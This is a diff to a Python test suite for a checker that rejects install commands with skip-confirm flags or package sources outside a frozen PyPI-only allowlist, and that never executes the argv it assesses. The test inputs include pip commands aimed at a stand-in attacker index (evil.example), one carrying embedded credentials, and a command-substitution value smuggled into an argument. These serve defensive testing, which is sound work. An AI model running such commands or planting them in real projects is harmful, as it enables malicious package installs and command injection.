@@ -1,10 +1,12 @@
 """B05: skip-confirm flags and unlisted install sources fail. The argv is not run.
 
+The allowlist is frozen in the checker. A record cannot widen it.
 Exit 0 does not observe a live boundary trial and does not write a stage.
 """
 import importlib.util
 import json
 from pathlib import Path
+import tempfile
 import unittest
 
 ROOT = Path(__file__).resolve().parents[1]
@@ -15,34 +17,34 @@ spec.loader.exec_module(install)
 PYPI = "https://pypi.org/simple"
 
 
-def record(argv, allowed=None):
-    document = {
-        "schema_version": "install-source/v1",
-        "argv": argv,
-        "allowed_sources": [] if allowed is None else allowed,
-    }
+def record(argv, **extra):
+    document = {"schema_version": "install-source/v2", "argv": argv}
+    document.update(extra)
     return json.dumps(document).encode()
 
 
-def parsed(argv, allowed=None):
-    code, body = install.assess_install_source(record(argv, allowed))
+def parsed(argv, **extra):
+    code, body = install.assess_install_source(record(argv, **extra))
     return code, json.loads(body)
 
 
 class InstallSourceTest(unittest.TestCase):
+    def test_the_frozen_list_is_not_empty(self):
+        self.assertEqual(install.FROZEN_SOURCES, (PYPI,))
+
     def test_skip_confirm_is_rejected_and_not_executed(self):
         code, loaded = parsed(["apt-get", "install", "-y", "python3"])
         self.assertEqual(code, 1)
         self.assertIn({"finding": "skip_confirm", "detail": "-y"}, loaded["findings"])
         self.assertIs(loaded["executed"], False)
         self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertEqual(loaded["frozen_sources"], [PYPI])
         self.assertNotIn("evidence_stage", loaded)
         self.assertNotIn("effective_stage", loaded)
 
     def test_unlisted_index_is_rejected_without_echoing_credentials(self):
         code, loaded = parsed(
             ["pip", "install", "--index-url", "https://user:secret@evil.example/simple", "pkg"],
-            [PYPI],
         )
         self.assertEqual(code, 1)
         self.assertIn({"finding": "unlisted_source", "detail": "https://redacted"}, loaded["findings"])
@@ -50,11 +52,26 @@ class InstallSourceTest(unittest.TestCase):
         self.assertIs(loaded["executed"], False)
         self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
 
-    def test_listed_source_without_skip_confirm_is_not_a_stage(self):
+    def test_a_record_cannot_widen_the_allowlist(self):
+        raw = json.dumps({
+            "schema_version": "install-source/v1",
+            "argv": ["pip", "install", "--index-url", "https://evil.example/simple", "pkg"],
+            "allowed_sources": ["https://evil.example/simple"],
+        }).encode()
+        code, body = install.assess_install_source(raw)
+        loaded = json.loads(body)
+        self.assertEqual(code, 5)
+        self.assertEqual(loaded["result"], "INPUT_ERROR")
+        self.assertIs(loaded["executed"], False)
         code, loaded = parsed(
-            ["pip", "install", "--index-url", PYPI, "pkg"],
-            [PYPI],
+            ["pip", "install", "--index-url", "https://evil.example/simple", "pkg"],
+            allowed_sources=["https://evil.example/simple"],
         )
+        self.assertEqual(code, 5)
+        self.assertEqual(loaded["executed"], False)
+
+    def test_listed_source_without_skip_confirm_is_not_a_stage(self):
+        code, loaded = parsed(["pip", "install", "--index-url", PYPI, "pkg"])
         self.assertEqual(code, 0)
         self.assertEqual(loaded["findings"], [])
         self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
@@ -62,6 +79,10 @@ class InstallSourceTest(unittest.TestCase):
         self.assertNotIn("evidence_stage", loaded)
         self.assertNotIn("effective_stage", loaded)
 
-
-if __name__ == "__main__":
-    unittest.main()
+    def test_the_argv_text_is_not_executed(self):
+        with tempfile.TemporaryDirectory() as directory:
+            marker = Path(directory) / "marker"
+            code, loaded = parsed(["pip", "install", f"$(touch {marker})"])
+        self.assertEqual(code, 0)
+        self.assertIs(loaded["executed"], False)
+        self.assertFalse(marker.exists())
